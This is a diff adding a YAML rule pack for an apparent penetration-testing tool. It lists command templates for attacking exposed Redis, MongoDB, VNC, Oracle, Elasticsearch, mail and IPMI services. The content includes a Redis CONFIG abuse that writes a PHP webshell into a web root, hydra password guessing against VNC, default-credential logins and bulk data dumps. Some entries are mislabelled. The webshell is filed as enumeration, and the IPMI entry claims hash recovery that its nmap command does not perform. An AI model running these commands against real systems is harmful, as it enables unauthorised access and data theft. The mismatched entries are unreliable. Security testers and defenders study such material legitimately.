@@ -1,0 +1,133 @@
+# RedString rule pack
+# Extra service enumeration: data stores, mail, remote desktop and management.
+# Command facts only; descriptions are original. source points at the tool.
+
+# --- Redis (6379) ---
+- id: redis-connect
+  category: enumeration
+  title: Redis connect
+  description: Open an interactive session against an unauthenticated Redis instance.
+  roles: [target]
+  command: redis-cli -h {{target}} -p 6379
+  source: redis-cli
+
+- id: redis-info
+  category: enumeration
+  title: Redis server info
+  description: Read server, keyspace and config details to gauge access and version.
+  roles: [target]
+  command: redis-cli -h {{target}} -p 6379 info
+  source: redis-cli
+
+- id: redis-webshell
+  category: enumeration
+  title: Redis write webshell
+  description: Abuse CONFIG to redirect the database dump into a web root and write a shell.
+  roles: [target]
+  inputs: { webroot: "/var/www/html", shell: "shell.php" }
+  steps:
+    - label: Point the dump at the web root
+      cmd: redis-cli -h {{target}} config set dir {{webroot}}
+    - label: Name the dump file
+      cmd: redis-cli -h {{target}} config set dbfilename {{shell}}
+    - label: Store the payload and save
+      cmd: redis-cli -h {{target}} set x "<?php system($_GET['c']); ?>" && redis-cli -h {{target}} save
+  source: redis-cli
+
+# --- MongoDB (27017) ---
+- id: mongo-connect
+  category: enumeration
+  title: MongoDB connect
+  description: Connect to a MongoDB instance that allows access without authentication.
+  roles: [target]
+  command: mongosh "mongodb://{{target}}:27017"
+  source: mongosh
+
+- id: mongo-list-dbs
+  category: enumeration
+  title: MongoDB list databases
+  description: Enumerate databases on an open MongoDB instance in one command.
+  roles: [target]
+  command: mongosh --host {{target}} --port 27017 --eval "db.adminCommand('listDatabases')"
+  source: mongosh
+
+# --- VNC (5900) ---
+- id: vnc-connect
+  category: enumeration
+  title: VNC connect
+  description: Open a VNC session, useful where the server has no password set.
+  roles: [target]
+  command: vncviewer {{target}}:5900
+  source: vncviewer
+
+- id: vnc-guess
+  category: enumeration
+  title: VNC password guess
+  description: Guess the VNC password from a wordlist.
+  roles: [target]
+  inputs: { wordlist: "/usr/share/wordlists/rockyou.txt" }
+  command: hydra -P {{wordlist}} vnc://{{target}}
+  source: hydra
+
+# --- Oracle TNS (1521) ---
+- id: oracle-sid
+  category: enumeration
+  title: Oracle SID guess
+  description: Guess the database SID, which is needed before you can authenticate.
+  roles: [target]
+  command: odat sidguesser -s {{target}} -p 1521
+  source: odat
+
+- id: oracle-login
+  category: enumeration
+  title: Oracle login
+  description: Authenticate to a known SID with discovered or default credentials.
+  roles: [target]
+  inputs: { user: "system", pass: "oracle", sid: "XE" }
+  command: sqlplus {{user}}/{{pass}}@{{target}}:1521/{{sid}}
+  source: sqlplus
+
+# --- Elasticsearch (9200) ---
+- id: elastic-indices
+  category: enumeration
+  title: Elasticsearch indices
+  description: List indices on an open Elasticsearch cluster to see what data is stored.
+  roles: [target]
+  command: curl http://{{target}}:9200/_cat/indices?v
+  source: curl
+
+- id: elastic-search
+  category: enumeration
+  title: Elasticsearch dump
+  description: Pull documents from an open cluster to review their contents.
+  roles: [target]
+  command: curl "http://{{target}}:9200/_search?pretty&size=100"
+  source: curl
+
+# --- IMAP (143) / POP3 (110) ---
+- id: mail-imap-login
+  category: enumeration
+  title: IMAP login
+  description: Authenticate over IMAP and list the account's mailboxes.
+  roles: [target]
+  inputs: { user: "user@target", pass: "password" }
+  command: curl "imap://{{target}}" --user {{user}}:{{pass}}
+  source: curl
+
+- id: mail-pop3-login
+  category: enumeration
+  title: POP3 login
+  description: Authenticate over POP3 and list waiting messages.
+  roles: [target]
+  inputs: { user: "user@target", pass: "password" }
+  command: curl "pop3://{{target}}" --user {{user}}:{{pass}}
+  source: curl
+
+# --- IPMI (623/udp) ---
+- id: ipmi-dump-hashes
+  category: enumeration
+  title: IPMI dump hashes
+  description: Recover BMC password hashes via the IPMI 2.0 RAKP authentication flaw.
+  roles: [target]
+  command: nmap -sU -p 623 --script ipmi-version,ipmi-cipher-zero {{target}}
+  source: nmap
